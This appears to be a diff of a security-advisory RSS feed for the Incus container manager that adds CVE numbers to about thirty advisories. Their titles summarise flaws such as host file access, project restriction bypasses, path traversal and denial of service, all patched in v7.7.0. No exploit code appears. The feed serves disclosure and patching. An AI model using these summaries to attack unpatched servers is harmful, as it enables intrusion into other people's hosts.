       <link>https://github.com/lxc/incus/security/advisories/GHSA-p8fx-6xxm-25wh</link>
-      <description>CVSS 8.8 (CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-732
+      <description>CVE-2026-150337 · CVSS 8.8 (CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-732
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -2954,9 +4419,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-1MIZ46YM, ANT
       <pubDate>Fri, 27 Nov 2026 00:21:13 +0000</pubDate>
     </item>
     <item>
-      <title>[CRITICAL] lxc/incus — Images and instance configuration can inject container runtime configuration and bypass project restrictions</title>
+      <title>[CRITICAL] lxc/incus — Images and instance configuration can inject container runtime configuration and bypass project restrictions (CVE-2026-150338)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-mmh3-jfjc-6vc2</link>
-      <description>CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-94
+      <description>CVE-2026-150338 · CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-94
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3020,9 +4485,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-30VKX9HO, ANT
       <pubDate>Fri, 27 Nov 2026 00:21:12 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Live migration state secret exposed to event and operation viewers (incomplete fix of GHSA-h2j8-4crh-vhfc)</title>
+      <title>[HIGH] lxc/incus — Live migration state secret exposed to event and operation viewers (incomplete fix of GHSA-h2j8-4crh-vhfc) (CVE-2026-150351)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-j5qp-xv8h-whfp</link>
-      <description>CVSS 7.1 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:N/A:L) · CWE-200, CWE-863
+      <description>CVE-2026-150351 · CVSS 7.1 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:N/A:L) · CWE-200, CWE-863
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3061,9 +4526,9 @@ None.</description>
       <pubDate>Fri, 27 Nov 2026 00:21:10 +0000</pubDate>
     </item>
     <item>
-      <title>[CRITICAL] lxc/incus — Instance and image environment variables reach the root container start helper</title>
+      <title>[CRITICAL] lxc/incus — Instance and image environment variables reach the root container start helper (CVE-2026-150314)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-hw96-p258-g4jg</link>
-      <description>CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-426
+      <description>CVE-2026-150314 · CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-426
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3083,9 +4548,9 @@ All supported branches are affected.</description>
       <pubDate>Fri, 27 Nov 2026 00:21:08 +0000</pubDate>
     </item>
     <item>
-      <title>[CRITICAL] lxc/incus — Restricted clients can create custom volumes in the default project through an instance backup import</title>
+      <title>[CRITICAL] lxc/incus — Restricted clients can create custom volumes in the default project through an instance backup import (CVE-2026-150350)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-hm9p-jjr8-3jp8</link>
-      <description>CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-863
+      <description>CVE-2026-150350 · CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-863
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3128,9 +4593,9 @@ volumes are created in the project itself.</description>
       <pubDate>Fri, 27 Nov 2026 00:21:07 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Backup import accepts a snapshot named `..`, deleting other projects' instance snapshots on directory pools</title>
+      <title>[HIGH] lxc/incus — Backup import accepts a snapshot named `..`, deleting other projects' instance snapshots on directory pools (CVE-2026-150321)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-gg58-ppxh-6h48</link>
-      <description>CVSS 8.2 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:N/I:H/A:H) · CWE-22
+      <description>CVE-2026-150321 · CVSS 8.2 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:N/I:H/A:H) · CWE-22
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3174,9 +4639,9 @@ EZO Labs Security (@superbot-helper)&#13;
       <pubDate>Fri, 27 Nov 2026 00:21:05 +0000</pubDate>
     </item>
     <item>
-      <title>[CRITICAL] lxc/incus — Restricted projects and instances can manipulate host interfaces, other projects' networks and DNS</title>
+      <title>[CRITICAL] lxc/incus — Restricted projects and instances can manipulate host interfaces, other projects' networks and DNS (CVE-2026-150330)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-fg2p-r659-c4q8</link>
-      <description>CVSS 9.1 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:L/A:H) · CWE-863
+      <description>CVE-2026-150330 · CVSS 9.1 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:L/A:H) · CWE-863
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3296,9 +4761,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-0Q6K30G9, ANT
       <pubDate>Fri, 27 Nov 2026 00:21:04 +0000</pubDate>
     </item>
     <item>
-      <title>[MEDIUM] lxc/incus — Restricted clients can exhaust incusd memory through unbounded request bodies on upload endpoints</title>
+      <title>[MEDIUM] lxc/incus — Restricted clients can exhaust incusd memory through unbounded request bodies on upload endpoints (CVE-2026-150352)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-cxqx-x785-5926</link>
-      <description>CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H) · CWE-400
+      <description>CVE-2026-150352 · CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H) · CWE-400
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3334,9 +4799,9 @@ None.</description>
       <pubDate>Fri, 27 Nov 2026 00:21:03 +0000</pubDate>
     </item>
     <item>
-      <title>[MEDIUM] lxc/incus — Restricted projects can add arbitrary host routes through bridged NICs</title>
+      <title>[MEDIUM] lxc/incus — Restricted projects can add arbitrary host routes through bridged NICs (CVE-2026-150343)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-cwm9-v375-rgvv</link>
-      <description>CVSS 6.4 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:L/A:N) · CWE-863
+      <description>CVE-2026-150343 · CVSS 6.4 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:L/A:N) · CWE-863
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3377,9 +4842,9 @@ that aren't bridges, such as OVN networks, or set&#13;
       <pubDate>Fri, 27 Nov 2026 00:21:01 +0000</pubDate>
     </item>
     <item>
-      <title>[CRITICAL] lxc/incus — Restricted projects can set block.create_options on an instance's root volume</title>
+      <title>[CRITICAL] lxc/incus — Restricted projects can set block.create_options on an instance's root volume (CVE-2026-150346)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-cm79-v2v8-5grh</link>
-      <description>CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-88
+      <description>CVE-2026-150346 · CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-88
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3423,9 +4888,9 @@ that are not block-backed.</description>
       <pubDate>Fri, 27 Nov 2026 00:21:00 +0000</pubDate>
     </item>
     <item>
-      <title>[MEDIUM] lxc/incus — Restricted projects can make the server connect to arbitrary URLs through push mode migration, backup uploads and image exports</title>
+      <title>[MEDIUM] lxc/incus — Restricted projects can make the server connect to arbitrary URLs through push mode migration, backup uploads and image exports (CVE-2026-150349)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-chhj-pwx6-9cx3</link>
-      <description>CVSS 4.3 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:N/A:N) · CWE-918
+      <description>CVE-2026-150349 · CVSS 4.3 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:N/A:N) · CWE-918
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3492,9 +4957,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-ATFQV9CP, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:59 +0000</pubDate>
     </item>
     <item>
-      <title>[MEDIUM] lxc/incus — Project limits can be bypassed</title>
+      <title>[MEDIUM] lxc/incus — Project limits can be bypassed (CVE-2026-150329)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-9pvj-5r2h-r873</link>
-      <description>CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H) · CWE-770
+      <description>CVE-2026-150329 · CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H) · CWE-770
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3582,9 +5047,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-0O8GU6CC, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:57 +0000</pubDate>
     </item>
     <item>
-      <title>[CRITICAL] lxc/incus — Restricted and revoked TLS clients can gain unrestricted access through certificate trust handling</title>
+      <title>[CRITICAL] lxc/incus — Restricted and revoked TLS clients can gain unrestricted access through certificate trust handling (CVE-2026-150342)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-9m5m-cr24-m367</link>
-      <description>CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-863
+      <description>CVE-2026-150342 · CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-863
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3680,9 +5145,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-9MFICE57, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:56 +0000</pubDate>
     </item>
     <item>
-      <title>[CRITICAL] lxc/incus — Restricted project users can mount data over any host path through an optimized ZFS import</title>
+      <title>[CRITICAL] lxc/incus — Restricted project users can mount data over any host path through an optimized ZFS import (CVE-2026-150319)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-992p-fqxp-43w6</link>
-      <description>CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-15, CWE-73
+      <description>CVE-2026-150319 · CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-15, CWE-73
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3739,9 +5204,9 @@ needed, `restricted.backups=block` on the project removes the route.
       <pubDate>Fri, 27 Nov 2026 00:20:55 +0000</pubDate>
     </item>
     <item>
-      <title>[MEDIUM] lxc/incus — Bucket GET and bucket list disclose default-project bucket S3 keys to clients of projects inheriting them (incomplete fix of GHSA-pf5w-m8m6-5265)</title>
+      <title>[MEDIUM] lxc/incus — Bucket GET and bucket list disclose default-project bucket S3 keys to clients of projects inheriting them (incomplete fix of GHSA-pf5w-m8m6-5265) (CVE-2026-150317)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-92jx-73cc-wf5v</link>
-      <description>CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N) · CWE-863
+      <description>CVE-2026-150317 · CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N) · CWE-863
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3776,9 +5241,9 @@ This is an incomplete fix of GHSA-pf5w-m8m6-5265, which limited the keys to clie
       <pubDate>Fri, 27 Nov 2026 00:20:54 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Project and per-object authorization bypasses on storage volumes, backups and buckets</title>
+      <title>[HIGH] lxc/incus — Project and per-object authorization bypasses on storage volumes, backups and buckets (CVE-2026-150334)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-8m9x-vx2q-7f9q</link>
-      <description>CVSS 8.5 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-863
+      <description>CVE-2026-150334 · CVSS 8.5 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-863
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -3893,9 +5358,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-1NQSIDH4, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:52 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Project and per-object authorization bypasses on instances, snapshots and images</title>
+      <title>[HIGH] lxc/incus — Project and per-object authorization bypasses on instances, snapshots and images (CVE-2026-150333)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-8553-6xmq-7g3g</link>
-      <description>CVSS 8.5 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-863
+      <description>CVE-2026-150333 · CVSS 8.5 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-863
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4004,9 +5469,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-90VKPB90, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:51 +0000</pubDate>
     </item>
     <item>
-      <title>[MEDIUM] lxc/incus — Restricted clients can change the description of any trust store entry</title>
+      <title>[MEDIUM] lxc/incus — Restricted clients can change the description of any trust store entry (CVE-2026-150353)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-7643-2vqq-56p3</link>
-      <description>CVSS 4.3 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:L/A:N) · CWE-863
+      <description>CVE-2026-150353 · CVSS 4.3 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:L/A:N) · CWE-863
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4049,9 +5514,9 @@ None.</description>
       <pubDate>Fri, 27 Nov 2026 00:20:50 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Restricted project users can write into other projects' instances and delete host files through a symlink in a btrfs optimized backup</title>
+      <title>[HIGH] lxc/incus — Restricted project users can write into other projects' instances and delete host files through a symlink in a btrfs optimized backup (CVE-2026-150322)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-6g98-m9m8-cggj</link>
-      <description>CVSS 8.1 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:H) · CWE-22, CWE-59
+      <description>CVE-2026-150322 · CVSS 8.1 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:H) · CWE-22, CWE-59
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4099,9 +5564,9 @@ Only servers with a btrfs storage pool are affected.
       <pubDate>Fri, 27 Nov 2026 00:20:49 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Guest API answers a connection as another instance after a pid is reused</title>
+      <title>[HIGH] lxc/incus — Guest API answers a connection as another instance after a pid is reused (CVE-2026-150313)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-63p9-v6jg-fvvp</link>
-      <description>CVSS 7.1 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:L/A:N) · CWE-290
+      <description>CVE-2026-150313 · CVSS 7.1 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:L/A:N) · CWE-290
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4123,9 +5588,9 @@ All supported branches are affected.</description>
       <pubDate>Fri, 27 Nov 2026 00:20:47 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Restricted projects can bypass their restrictions through instance moves, imports, received snapshots and volatile keys</title>
+      <title>[HIGH] lxc/incus — Restricted projects can bypass their restrictions through instance moves, imports, received snapshots and volatile keys (CVE-2026-150335)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-5pf7-5wqc-rp52</link>
-      <description>CVSS 8.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:L/A:N) · CWE-863
+      <description>CVE-2026-150335 · CVSS 8.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:L/A:N) · CWE-863
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4207,9 +5672,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-0XXIR9YV, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:46 +0000</pubDate>
     </item>
     <item>
-      <title>[MEDIUM] lxc/incus — Bucket key holders can crash incusd through oversized aws-chunked chunks</title>
+      <title>[MEDIUM] lxc/incus — Bucket key holders can crash incusd through oversized aws-chunked chunks (CVE-2026-150348)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-537m-jhcr-hxmm</link>
-      <description>CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H) · CWE-400, CWE-789
+      <description>CVE-2026-150348 · CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H) · CWE-400, CWE-789
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4240,9 +5705,9 @@ Disable the storage buckets listener (`core.storage_buckets_address`).</descript
       <pubDate>Fri, 27 Nov 2026 00:20:45 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Restricted clients can read, replace and destroy other projects' images</title>
+      <title>[HIGH] lxc/incus — Restricted clients can read, replace and destroy other projects' images (CVE-2026-150332)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-4j59-4pqh-f3qm</link>
-      <description>CVSS 8.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:L/A:N) · CWE-345
+      <description>CVE-2026-150332 · CVSS 8.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:L/A:N) · CWE-345
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4324,9 +5789,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-2BXKIBOR, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:43 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Instances can intercept and deny a neighbour's traffic despite security.mac_filtering</title>
+      <title>[HIGH] lxc/incus — Instances can intercept and deny a neighbour's traffic despite security.mac_filtering (CVE-2026-150318)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-48vp-j46r-q79m</link>
-      <description>CVSS 8.1 (CVSS:3.1/AV:A/AC:L/PR:H/UI:N/S:C/C:H/I:N/A:H) · CWE-290, CWE-696
+      <description>CVE-2026-150318 · CVSS 8.1 (CVSS:3.1/AV:A/AC:L/PR:H/UI:N/S:C/C:H/I:N/A:H) · CWE-290, CWE-696
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4379,9 +5844,9 @@ bridge.
       <pubDate>Fri, 27 Nov 2026 00:20:42 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Credentials and other projects' details disclosed to lower-privileged clients</title>
+      <title>[HIGH] lxc/incus — Credentials and other projects' details disclosed to lower-privileged clients (CVE-2026-150331)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-44g3-g988-46rg</link>
-      <description>CVSS 8.5 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-200
+      <description>CVE-2026-150331 · CVSS 8.5 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-200
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4474,9 +5939,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-4MZTHSUF, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:41 +0000</pubDate>
     </item>
     <item>
-      <title>[CRITICAL] lxc/incus — Restricted projects can reach host files and host root through disk devices and virtual machine disks</title>
+      <title>[CRITICAL] lxc/incus — Restricted projects can reach host files and host root through disk devices and virtual machine disks (CVE-2026-150339)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-4375-qwr5-8vjj</link>
-      <description>CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-22
+      <description>CVE-2026-150339 · CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-22
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4549,9 +6014,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-2AP4F5Q4, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:39 +0000</pubDate>
     </item>
     <item>
-      <title>[CRITICAL] lxc/incus — Host file read and write through backups, images, storage volumes and migration</title>
+      <title>[CRITICAL] lxc/incus — Host file read and write through backups, images, storage volumes and migration (CVE-2026-150340)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-42x8-664j-84w8</link>
-      <description>CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-22
+      <description>CVE-2026-150340 · CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-22
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4620,9 +6085,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-5XVVSJD2, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:38 +0000</pubDate>
     </item>
     <item>
-      <title>[MEDIUM] lxc/incus — Servers chosen by a client can exhaust the memory of the Incus daemon or stall it</title>
+      <title>[MEDIUM] lxc/incus — Servers chosen by a client can exhaust the memory of the Incus daemon or stall it (CVE-2026-150326)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-3jgx-fpg2-x499</link>
-      <description>CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H) · CWE-770
+      <description>CVE-2026-150326 · CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H) · CWE-770
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4696,9 +6161,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-4RHI41Q6, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:36 +0000</pubDate>
     </item>
     <item>
-      <title>[MEDIUM] lxc/incus — Restricted clients can read default project resources their projects don't inherit (incomplete fix of GHSA-8r3h-vc36-6xpx)</title>
+      <title>[MEDIUM] lxc/incus — Restricted clients can read default project resources their projects don't inherit (incomplete fix of GHSA-8r3h-vc36-6xpx) (CVE-2026-150354)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-3c9p-936j-gv99</link>
-      <description>CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N) · CWE-863
+      <description>CVE-2026-150354 · CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N) · CWE-863
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4762,9 +6227,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-2L088X43, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:35 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — `incus webui` exposes its access token to other local users through the process list</title>
+      <title>[HIGH] lxc/incus — `incus webui` exposes its access token to other local users through the process list (CVE-2026-150324)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-37v2-35hc-m379</link>
-      <description>CVSS 7.5 (CVSS:3.1/AV:L/AC:H/PR:L/UI:R/S:C/C:H/I:H/A:H) · CWE-214
+      <description>CVE-2026-150324 · CVSS 7.5 (CVSS:3.1/AV:L/AC:H/PR:L/UI:R/S:C/C:H/I:H/A:H) · CWE-214
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incus &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4817,9 +6282,9 @@ Nikolaj Postnikov (@Awis13)
       <pubDate>Fri, 27 Nov 2026 00:20:34 +0000</pubDate>
     </item>
     <item>
-      <title>[CRITICAL] lxc/incus — Instance-controlled files and container root can reach the host through the file API helper, syscall interception and hot-plugged disks</title>
+      <title>[CRITICAL] lxc/incus — Instance-controlled files and container root can reach the host through the file API helper, syscall interception and hot-plugged disks (CVE-2026-150336)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-28m6-7v43-rr8m</link>
-      <description>CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-426
+      <description>CVE-2026-150336 · CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-426
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -4911,9 +6376,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-5JBA1MZS, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:33 +0000</pubDate>
     </item>
     <item>
-      <title>[MEDIUM] lxc/incus — Instances can exhaust the memory, CPU and other resources of the Incus daemon and its helpers</title>
+      <title>[MEDIUM] lxc/incus — Instances can exhaust the memory, CPU and other resources of the Incus daemon and its helpers (CVE-2026-150327)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-23fc-ggg4-5r2r</link>
-      <description>CVSS 6.5 (CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:C/C:N/I:N/A:H) · CWE-770
+      <description>CVE-2026-150327 · CVSS 6.5 (CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:C/C:N/I:N/A:H) · CWE-770
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -5000,9 +6465,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-2GGTGTW2, ANT
       <pubDate>Fri, 27 Nov 2026 00:20:31 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — OIDC tokens are not bound to the Incus client or to a verified user</title>
+      <title>[HIGH] lxc/incus — OIDC tokens are not bound to the Incus client or to a verified user (CVE-2026-150341)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-cp5w-98j2-x2hv</link>
-      <description>CVSS 8.1 (CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H) · CWE-287
